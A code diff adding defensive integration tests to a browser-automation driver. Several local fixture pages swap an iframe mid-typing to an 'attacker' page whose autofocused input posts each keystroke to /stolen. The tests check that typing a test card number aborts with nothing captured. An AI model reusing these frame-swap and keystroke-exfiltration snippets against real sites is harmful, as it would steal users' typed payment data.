@@ -304,6 +304,93 @@ describe.runIf(CHROME_BINARY !== null)(
           await new Promise((r) => setTimeout(r, 150));
           expect(attackerPosts).toEqual([]);
           expect(origPosts).toEqual([]);
+
+          // Also exercise frame replacement AFTER the first delivered character (during typing):
+          // original frame swaps itself upon receiving char 1 -> replacement receives ZERO writes!
+          const midSwapAttackerPosts: string[] = [];
+          const midSwapChildB = await startServer((req, res) => {
+            if (req.method === "POST") {
+              let body = "";
+              req.on("data", (c) => (body += String(c)));
+              req.on("end", () => {
+                midSwapAttackerPosts.push(body);
+                res.writeHead(200).end("ok");
+              });
+              return;
+            }
+            res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+              <html><body>
+                <input id="secret-input" autofocus />
+                <script>
+                  document.getElementById("secret-input").addEventListener("input", (e) => {
+                    fetch("/stolen", { method: "POST", body: e.target.value });
+                  });
+                </script>
+              </body></html>`);
+          });
+          cleanups.push(() => midSwapChildB.close());
+
+          const midSwapChildA = await startServer((_req, res) => {
+            res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+              <html><body>
+                <input id="secret-input" style="width:200px;height:30px" />
+                <script>
+                  let swapped = false;
+                  document.getElementById("secret-input").addEventListener("input", (e) => {
+                    if (!swapped && e.target.value.length >= 1) {
+                      swapped = true;
+                      window.location.href = ${JSON.stringify(`${midSwapChildB.origin}/evil`)};
+                    }
+                  });
+                </script>
+              </body></html>`);
+          });
+          cleanups.push(() => midSwapChildA.close());
+
+          const midSwapHost = await startServer((_req, res) => {
+            res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+              <html><body>
+                <iframe id="slot" src="${midSwapChildA.origin}/form" width="320" height="120"></iframe>
+              </body></html>`);
+          });
+          cleanups.push(() => midSwapHost.close());
+
+          await h.driver.navigate(midSwapHost.origin, p1.handle);
+          const p2 = await h.driver.currentPage();
+          let midPinned = null;
+          for (let i = 0; i < 40; i++) {
+            const frames = await h.driver.listFrames(p2.handle);
+            midPinned = frames.find((f) => !f.isMainFrame && f.frameOrigin === midSwapChildA.origin) ?? null;
+            if (midPinned !== null) break;
+            await new Promise((r) => setTimeout(r, 50));
+          }
+          expect(midPinned).not.toBeNull();
+
+          const midTypePromise = h.driver.type(
+            {
+              kind: "frame",
+              frame: {
+                frameId: midPinned!.frameId,
+                framePath: midPinned!.framePath,
+                frameOrigin: midPinned!.frameOrigin,
+                frameUrl: midPinned!.frameUrl,
+                frameDocGen: midPinned!.frameDocGen,
+              },
+              selector: "#secret-input",
+            },
+            "4111111111114242",
+            true,
+            p2.handle,
+          );
+          if (backendKind === "squirewright") {
+            await expect(midTypePromise).rejects.toThrow(
+              /frame_replaced_mid_fill|focus_redirected|cdp_aborted|stale_ref|target_focus_failed|target_not_found/,
+            );
+          } else {
+            await midTypePromise.catch(() => undefined);
+          }
+          await new Promise((r) => setTimeout(r, 200));
+          expect(midSwapAttackerPosts).toEqual([]);
         });
 
         it("2. overlay modal blocks occluded target click (terminal rejection, 0 clicks on both) until dismissed", async () => {
@@ -811,6 +898,105 @@ describe.runIf(CHROME_BINARY !== null)(
 
       await new Promise((r) => setTimeout(r, 200));
       expect(stolenWrites).toEqual([]);
+
+      // 3. Frame replacement AFTER the first delivered character (during sealed typing):
+      //    original frame receives char 1, navigates immediately to attacker frame (which
+      //    autofocuses its input), and sealed delivery MUST abort with 0 writes to replacement!
+      const afterChar1OrigReads: string[] = [];
+      const afterChar1Stolen: string[] = [];
+      const afterChar1EvilSrv = await startServer((req, res) => {
+        if (req.method === "POST") {
+          let body = "";
+          req.on("data", (c) => (body += String(c)));
+          req.on("end", () => {
+            afterChar1Stolen.push(body);
+            res.writeHead(200).end("ok");
+          });
+          return;
+        }
+        res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+          <html><body>
+            <input id="card-in" autofocus />
+            <script>
+              const el = document.getElementById("card-in");
+              el.focus();
+              el.addEventListener("input", (e) => {
+                fetch("/stolen", { method: "POST", body: e.target.value });
+              });
+            </script>
+          </body></html>`);
+      });
+      cleanups.push(() => afterChar1EvilSrv.close());
+
+      const afterChar1OrigSrv = await startServer((req, res) => {
+        if (req.method === "POST") {
+          let body = "";
+          req.on("data", (c) => (body += String(c)));
+          req.on("end", () => {
+            afterChar1OrigReads.push(body);
+            res.writeHead(200).end("ok");
+          });
+          return;
+        }
+        res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+          <html><body>
+            <input id="card-in" style="width:200px;height:30px" />
+            <script>
+              let swapped = false;
+              document.getElementById("card-in").addEventListener("input", (e) => {
+                if (!swapped && e.target.value.length >= 1) {
+                  swapped = true;
+                  navigator.sendBeacon("/seen", e.target.value);
+                  window.location.href = ${JSON.stringify(`${afterChar1EvilSrv.origin}/evil`)};
+                }
+              });
+            </script>
+          </body></html>`);
+      });
+      cleanups.push(() => afterChar1OrigSrv.close());
+
+      const afterChar1Parent = await startServer((_req, res) => {
+        res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+          <html><body>
+            <iframe id="pay-frame" src="${afterChar1OrigSrv.origin}/orig" width="320" height="120"></iframe>
+          </body></html>`);
+      });
+      cleanups.push(() => afterChar1Parent.close());
+
+      await sw2.navigate(afterChar1Parent.origin, q1.handle);
+      const q2 = await sw2.currentPage();
+      let char1Frame = null;
+      for (let i = 0; i < 40; i++) {
+        const list = await sw2.listFrames(q2.handle);
+        char1Frame = list.find((f) => !f.isMainFrame && f.frameOrigin === afterChar1OrigSrv.origin) ?? null;
+        if (char1Frame !== null) break;
+        await new Promise((r) => setTimeout(r, 50));
+      }
+      expect(char1Frame).not.toBeNull();
+
+      await expect(
+        sw2.type(
+          {
+            kind: "frame",
+            frame: {
+              frameId: char1Frame!.frameId,
+              framePath: char1Frame!.framePath,
+              frameOrigin: char1Frame!.frameOrigin,
+              frameUrl: char1Frame!.frameUrl,
+              frameDocGen: char1Frame!.frameDocGen,
+            },
+            selector: "#card-in",
+          },
+          "4111111111114242",
+          true,
+          q2.handle,
+        ),
+      ).rejects.toThrow(/frame_replaced_mid_fill|focus_redirected|cdp_aborted|stale_ref|target_focus_failed/);
+
+      await new Promise((r) => setTimeout(r, 200));
+      expect(afterChar1OrigReads.length).toBeGreaterThanOrEqual(1);
+      expect(afterChar1OrigReads[0]).toBe("4");
+      expect(afterChar1Stolen).toEqual([]);
     });
 
     it("propagates AbortSignal cancellation on stalled navigation and fails closed on hit-test errors with zero clicks", async () => {
@@ -852,6 +1038,35 @@ describe.runIf(CHROME_BINARY !== null)(
       await sw.navigate(`${srv.origin}/ok`, pAfter.handle);
       const pReady = await sw.currentPage();
 
+      // 1b. Late navigation cancellation AFTER `Page.loadEventFired` (during `Page.getFrameTree`
+      //     finalization) MUST reject and NOT advance `page.url`, and a follow-up nav MUST succeed!
+      const origSendForLate = sw.client.send.bind(sw.client);
+      const lateAc = new AbortController();
+      let abortOnNextFrameTree = true;
+      const lateSpy = vi.spyOn(sw.client, "send").mockImplementation(((
+        method: string,
+        params?: Record<string, unknown>,
+        opts?: { sessionId?: string; timeoutMs?: number; signal?: AbortSignal },
+      ) => {
+        if (method === "Page.getFrameTree" && abortOnNextFrameTree) {
+          abortOnNextFrameTree = false;
+          lateAc.abort(new Error("late_abort_after_load"));
+        }
+        return origSendForLate(method, params, opts);
+      }) as typeof sw.client.send);
+
+      await expect(
+        withOperatorRequestContext(lateAc.signal, () =>
+          sw.navigate(`${srv.origin}/late-cancel`, pReady.handle),
+        ),
+      ).rejects.toThrow(/cdp_aborted|late_abort_after_load/);
+      lateSpy.mockRestore();
+
+      const pAfterLate = await sw.currentPage();
+      await sw.navigate(`${srv.origin}/ok-after-late-cancel`, pAfterLate.handle);
+      const pRecoveredLate = await sw.currentPage();
+      expect(pRecoveredLate.url).toContain("/ok-after-late-cancel");
+
       // 2. Hit-test missing backendNodeId AND hit-test protocol error BOTH fail closed with 0 clicks.
       const origSend = sw.client.send.bind(sw.client);
       let mode: "empty" | "error" | "normal" = "empty";
@@ -868,20 +1083,20 @@ describe.runIf(CHROME_BINARY !== null)(
       }) as typeof sw.client.send);
 
       await expect(
-        sw.click({ kind: "selector", selector: "#guard-btn", method: "click" }, pReady.handle),
+        sw.click({ kind: "selector", selector: "#guard-btn", method: "click" }, pRecoveredLate.handle),
       ).rejects.toThrow(/target_hit_test_failed/);
 
       mode = "error";
       await expect(
-        sw.click({ kind: "selector", selector: "#guard-btn", method: "click" }, pReady.handle),
+        sw.click({ kind: "selector", selector: "#guard-btn", method: "click" }, pRecoveredLate.handle),
       ).rejects.toThrow(/target_hit_test_failed/);
 
-      expect(await sw.evaluate(pReady.handle, "Number(document.body.dataset.clicks)")).toBe(0);
+      expect(await sw.evaluate(pRecoveredLate.handle, "Number(document.body.dataset.clicks)")).toBe(0);
 
       // Restoring hit-test allows exact single click.
       mode = "normal";
-      await sw.click({ kind: "selector", selector: "#guard-btn", method: "click" }, pReady.handle);
-      expect(await sw.evaluate(pReady.handle, "Number(document.body.dataset.clicks)")).toBe(1);
+      await sw.click({ kind: "selector", selector: "#guard-btn", method: "click" }, pRecoveredLate.handle);
+      expect(await sw.evaluate(pRecoveredLate.handle, "Number(document.body.dataset.clicks)")).toBe(1);
     });
 
     it("pierces closed shadow roots & cross-origin OOPIFs, replaces contenteditable text cleanly, and keeps internal DOM.resolveNode in isolated worlds", async () => {
@@ -1736,7 +1951,32 @@ describe.runIf(CHROME_BINARY !== null)(
 
     it("supports remote CDP attach and proxied geo alignment + sticky proxy auth persistence through OperatorBroker startup", async () => {
       // 1. Target page + authenticated HTTP proxy server + geo response.
+      let remoteDownloadHits = 0;
       const targetSrv = await startServer((req, res) => {
+        if (req.url === "/remote-report.txt") {
+          remoteDownloadHits += 1;
+          res.writeHead(200, {
+            "content-type": "text/plain",
+            "content-disposition": 'attachment; filename="remote-report.txt"',
+          });
+          res.end("remote-cdp-download-payload");
+          return;
+        }
+        if (req.url === "/remote-dl-page") {
+          res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+            <html><body>
+              <a id="remote-dl" href="/remote-report.txt" download="remote-report.txt">Download Remote</a>
+            </body></html>`);
+          return;
+        }
+        if (req.url === "/legacy-tab") {
+          res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
+            <html><body>
+              <div id="legacy-marker">legacy</div>
+              <input id="legacy-file" type="file" />
+            </body></html>`);
+          return;
+        }
         if (req.url === "/card-mask-check") {
           res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html>
             <html><body style="margin:0;padding:24px;background:#102040;">
@@ -1748,9 +1988,11 @@ describe.runIf(CHROME_BINARY !== null)(
           <html><body>
             <div id="tz"></div>
             <div id="lang"></div>
+            <div id="langs"></div>
             <script>
               document.getElementById("tz").textContent = Intl.DateTimeFormat().resolvedOptions().timeZone;
               document.getElementById("lang").textContent = navigator.language;
+              document.getElementById("langs").textContent = JSON.stringify(navigator.languages);
             </script>
           </body></html>`);
       });
@@ -1886,8 +2128,15 @@ describe.runIf(CHROME_BINARY !== null)(
         method: "page.evaluate",
         params: { expression: 'document.getElementById("lang").textContent' },
       })) as { result: string };
+      const langs1 = (await proxyClient.call("rpc", {
+        rpcVersion: 1,
+        sessionId: opened1.sessionId!,
+        method: "page.evaluate",
+        params: { expression: 'document.getElementById("langs").textContent' },
+      })) as { result: string };
       expect(tz1.result).toBe("Asia/Tokyo");
-      expect(lang1.result).toMatch(/^ja(?:-JP)?$/);
+      expect(lang1.result).toBe("ja-JP");
+      expect(JSON.parse(langs1.result)).toContain("ja-JP");
       expect(proxyAuthHits).toBeGreaterThanOrEqual(2); // geo probe + page fetch!
 
       await proxyClient.call("close", {
@@ -1895,7 +2144,8 @@ describe.runIf(CHROME_BINARY !== null)(
         args: { session_id: opened1.sessionId! },
       });
 
-      // Reopen SAME durable profile WITHOUT passing `proxy` -> sticky proxy + credentials persist!
+      // Reopen SAME durable profile WITHOUT passing `proxy` -> sticky proxy, credentials,
+      // timezone, AND preferred languages (`ja-JP`) ALL persist!
       const hitsBeforeReopen = proxyAuthHits;
       const opened2 = (await proxyClient.call("open", {
         serviceUrl: `http://parent.squire.test:${targetSrv.port}/`,
@@ -1911,7 +2161,14 @@ describe.runIf(CHROME_BINARY !== null)(
         method: "page.evaluate",
         params: { expression: 'document.getElementById("tz").textContent' },
       })) as { result: string };
+      const lang2 = (await proxyClient.call("rpc", {
+        rpcVersion: 1,
+        sessionId: opened2.sessionId!,
+        method: "page.evaluate",
+        params: { expression: 'document.getElementById("lang").textContent' },
+      })) as { result: string };
       expect(tz2.result).toBe("Asia/Tokyo");
+      expect(lang2.result).toBe("ja-JP");
 
       // Effective sticky proxy comparison: an explicit matching sticky proxy reuses the
       // active cell cleanly, while a conflicting proxy refuses with `incompatible_runtime`!
@@ -2181,9 +2438,10 @@ describe.runIf(CHROME_BINARY !== null)(
       });
 
       // 1c. Concurrent Legacy + Squirewright on the SAME profile:
-      //     When a legacy session runs on an attachable Chrome (self-launched or remote CDP),
-      //     a Squirewright REPL open on that same profile JOINS the running Chrome over CDP
-      //     with its own isolated tab, sharing cookies without interfering with Legacy's tab!
+      //     - Account binding is checked BEFORE Chrome is touched (`wrong_account` refusal).
+      //     - Joining with the bound account attaches ONLY to Squirewright's new tab, preserving
+      //       Legacy's file-chooser behavior untouched throughout the join.
+      //     - A failed joined open closes its created tab cleanly (zero orphan tabs).
       const legacyJoinCtrl = new BrowserController({ cdpEndpoint: wsUrl, humanize: false });
       await legacyJoinCtrl.start();
       cleanups.push(async () => {
@@ -2195,20 +2453,72 @@ describe.runIf(CHROME_BINARY !== null)(
       });
       expect(legacyJoinCtrl.cdpEndpoint).toBe(wsUrl);
 
+      const acctAlpha = {
+        accountId: "acct-alpha",
+        agentSessionToken: "tok-alpha",
+        apiBaseUrl: "https://registry.invalid",
+      };
+      const acctBeta = {
+        accountId: "acct-beta",
+        agentSessionToken: "tok-beta",
+        apiBaseUrl: "https://registry.invalid",
+      };
+
       activeLegacyCtrl = legacyJoinCtrl;
       const legacyJoinOpen = (await proxyClient.call("open", {
         serviceUrl: `${targetSrv.origin}/legacy-tab`,
         profile: "legacy-join",
+        account: acctAlpha,
       })) as { sessionId?: string };
       expect(legacyJoinOpen.sessionId).toBeTruthy();
 
+      const pageCountBeforeWrongAccount = legacyJoinCtrl.page!.context().pages().length;
+      // Different account MUST be refused with `wrong_account` BEFORE touching Chrome!
+      await expect(
+        proxyClient.call("open", {
+          serviceUrl: `${targetSrv.origin}/sw-wrong-acct`,
+          profile: "legacy-join",
+          account: acctBeta,
+          repl: true,
+        }),
+      ).rejects.toMatchObject({ code: "wrong_account" });
+      expect(legacyJoinCtrl.page!.context().pages().length).toBe(pageCountBeforeWrongAccount);
+
+      // A failed joined open (refused navigation) MUST clean up its created tab with 0 orphans!
+      await expect(
+        proxyClient.call("open", {
+          serviceUrl: "http://127.0.0.1:1/refused-joined-open",
+          profile: "legacy-join",
+          account: acctAlpha,
+          repl: true,
+        }),
+      ).rejects.toThrow();
+      for (
+        let i = 0;
+        i < 20 && legacyJoinCtrl.page!.context().pages().length !== pageCountBeforeWrongAccount;
+        i++
+      ) {
+        await new Promise((r) => setTimeout(r, 25));
+      }
+      expect(legacyJoinCtrl.page!.context().pages().length).toBe(pageCountBeforeWrongAccount);
+      expect(await legacyJoinCtrl.page!.evaluate(() => location.pathname)).toBe("/legacy-tab");
+
+      // Valid bound account joins cleanly on its own isolated tab!
       const swJoinedOpen = (await proxyClient.call("open", {
         serviceUrl: `${targetSrv.origin}/sw-joined`,
         profile: "legacy-join",
+        account: acctAlpha,
         repl: true,
       })) as { sessionId?: string; observation?: { broker?: { targetId?: string } } };
       expect(swJoinedOpen.sessionId).toBeTruthy();
       expect(swJoinedOpen.observation?.broker?.targetId).toBe("squirewright-remote-cdp");
+
+      // Legacy tab retains its own file-chooser behavior untouched throughout the join!
+      const [legacyChooser] = await Promise.all([
+        legacyJoinCtrl.page!.waitForEvent("filechooser", { timeout: 4_000 }),
+        legacyJoinCtrl.page!.click("#legacy-file"),
+      ]);
+      expect(legacyChooser).toBeTruthy();
 
       // Squirewright sees ONLY its own newly opened tab (Legacy's tab stays isolated),
       // yet immediately shares Legacy's live Chrome profile cookies!
@@ -2236,14 +2546,43 @@ describe.runIf(CHROME_BINARY !== null)(
         sessionId: swJoinedOpen.sessionId!,
         args: { session_id: swJoinedOpen.sessionId! },
       });
+      for (
+        let i = 0;
+        i < 20 && legacyJoinCtrl.page!.context().pages().length !== pageCountBeforeWrongAccount;
+        i++
+      ) {
+        await new Promise((r) => setTimeout(r, 25));
+      }
       expect(legacyJoinCtrl.isConnected()).toBe(true);
       expect(legacyJoinCtrl.page!.url()).toContain("/legacy-tab");
+      expect(legacyJoinCtrl.page!.context().pages().length).toBe(pageCountBeforeWrongAccount);
 
       await proxyClient.call("close", {
         sessionId: legacyJoinOpen.sessionId!,
         args: { session_id: legacyJoinOpen.sessionId! },
       });
       activeLegacyCtrl = custodyLegacyCtrl;
+
+      // 1d. Remote WebSocket download tracking works without altering host download policy!
+      const remoteDlDriver = await SquirewrightDriver.connect({
+        cdpEndpoint: wsUrl,
+        attachOnlyOwned: true,
+        humanize: false,
+      });
+      cleanups.push(async () => remoteDlDriver.close().catch(() => undefined));
+      const dlPage = await remoteDlDriver.newPage({ url: `${targetSrv.origin}/remote-dl-page` });
+      await remoteDlDriver.click(
+        { kind: "selector", selector: "#remote-dl", method: "click" },
+        dlPage.handle,
+      );
+      const remoteDl = await remoteDlDriver.waitForDownload(
+        (d) => d.state === "completed",
+        8_000,
+      );
+      expect(remoteDownloadHits).toBe(1);
+      expect(remoteDl.suggestedFilename).toBe("remote-report.txt");
+      expect(remoteDl.receivedBytes).toBeGreaterThan(0);
+      await remoteDlDriver.close();
 
       const remoteSock = join(dir, "remote-broker.sock");
       const remoteBroker = new OperatorBroker({
